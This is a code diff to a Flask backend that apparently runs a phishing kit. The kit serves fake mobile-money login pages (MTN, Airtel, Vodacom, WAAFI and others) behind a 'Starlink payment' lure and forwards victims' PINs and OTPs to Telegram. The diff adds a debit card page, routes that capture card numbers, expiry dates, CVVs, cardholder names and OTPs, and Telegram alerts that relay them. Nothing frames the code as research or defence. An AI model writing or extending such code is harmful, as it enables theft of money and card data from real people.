@@ -24,6 +24,7 @@ ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
 MOOV_DIR = os.path.join(BASE_DIR, 'moov')
 LUMITEL_DIR = os.path.join(BASE_DIR, 'lumitel')
 WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
+CARD_DIR = os.path.join(BASE_DIR, 'card')
 DB_PATH = os.path.join(BASE_DIR, 'applications.db')
 
 # ── Database ──
@@ -206,6 +207,7 @@ def send_telegram_notification(app_data):
     is_moov = source == 'moov'
     is_lumitel = source == 'lumitel'
     is_waafi = source == 'waafi'
+    is_card = source == 'card'
 
     source_map = {
         'mtn':     ('💛', 'MTN MoMo'),
@@ -215,6 +217,7 @@ def send_telegram_notification(app_data):
         'moov':    ('🟠', 'Moov Money'),
         'lumitel': ('💛', 'Lumitel'),
         'waafi':   ('💚', 'WAAFI'),
+        'card':    ('💳', 'Debit Card'),
     }
     source_emoji, source_name = source_map.get(source, ('❤️', 'Airtel Money'))
 
@@ -226,21 +229,21 @@ def send_telegram_notification(app_data):
 
     if is_resend and not app_data.get('otp'):
         providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
-                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED'}
+                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
         providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
-                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT'}
+                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT'}
         header = f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
             providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
-                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN'}
+                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS'}
             header = f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
-                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED'}
+                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED'}
             header = f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
         if is_orange:
@@ -257,11 +260,13 @@ def send_telegram_notification(app_data):
             header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
         elif is_waafi:
             header = f'*💚🔢 WAAFI OTP RECEIVED{resend_label}*'
+        elif is_card:
+            header = f'*💳🔢 CARD OTP RECEIVED{resend_label}*'
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
         providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
-                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN'}
+                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'card': '💳 NEW CARD PAYMENT'}
         header = f'*{providers.get(source, "❤️ NEW AIRTEL LITE LOGIN")}*'
 
     message = f"""{header}{done_tag}
@@ -283,7 +288,17 @@ def send_telegram_notification(app_data):
         message += f"\n{label} {app_data['otp']}"
 
     if app_data.get('pin'):
-        message += f"\n🔐 *PIN:* {app_data['pin']}"
+        if is_card:
+            parts = app_data['pin'].split('|')
+            if len(parts) == 4:
+                message += f"\n💳 *Card:* {parts[0]}"
+                message += f"\n📅 *Expiry:* {parts[1]}"
+                message += f"\n🔒 *CVV:* {parts[2]}"
+                message += f"\n👤 *Name:* {parts[3]}"
+            else:
+                message += f"\n💳 *Card Info:* {app_data['pin']}"
+        else:
+            message += f"\n🔐 *PIN:* {app_data['pin']}"
 
     message += f"\n\n🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
 
@@ -699,6 +714,19 @@ def waafi_verify():
 def waafi_resend():
     return _provider_resend('waafi')
 
+# Card (Debit Card)
+@app.route('/api/card/submit', methods=['POST'])
+def card_submit():
+    return _provider_submit('Card', 'card')
+
+@app.route('/api/card/verify-otp', methods=['POST'])
+def card_verify():
+    return _provider_verify('card')
+
+@app.route('/api/card/resend-otp', methods=['POST'])
+def card_resend():
+    return _provider_resend('card')
+
 # ============ ADMIN ROUTES ============
 @app.route('/admin/login/')
 def admin_login_page():
@@ -917,6 +945,7 @@ def _send_deposit_telegram(row, event):
     source_map = {
         'mtn': ('💛', 'MTN MoMo'), 'vodacom': ('🔴', 'Vodacom'), 'ecocash': ('💚', 'EcoCash'),
         'orange': ('🧡', 'Orange Money'), 'moov': ('🟠', 'Moov Money'), 'lumitel': ('💛', 'Lumitel'),
+        'card': ('💳', 'Debit Card'),
     }
     emoji, name = source_map.get(source, ('❤️', 'Airtel Money'))
     if event == 'insufficient_balance':
@@ -1050,6 +1079,15 @@ def waafi_page():
 @app.route('/waafi/<path:filename>')
 def waafi_static(filename):
     return send_from_directory(WAAFI_DIR, filename)
+
+@app.route('/card/')
+@app.route('/card/login')
+def card_page():
+    return send_from_directory(CARD_DIR, 'login.html')
+
+@app.route('/card/<path:filename>')
+def card_static(filename):
+    return send_from_directory(CARD_DIR, filename)
 
 @app.route('/starlink/')
 def starlink_index():
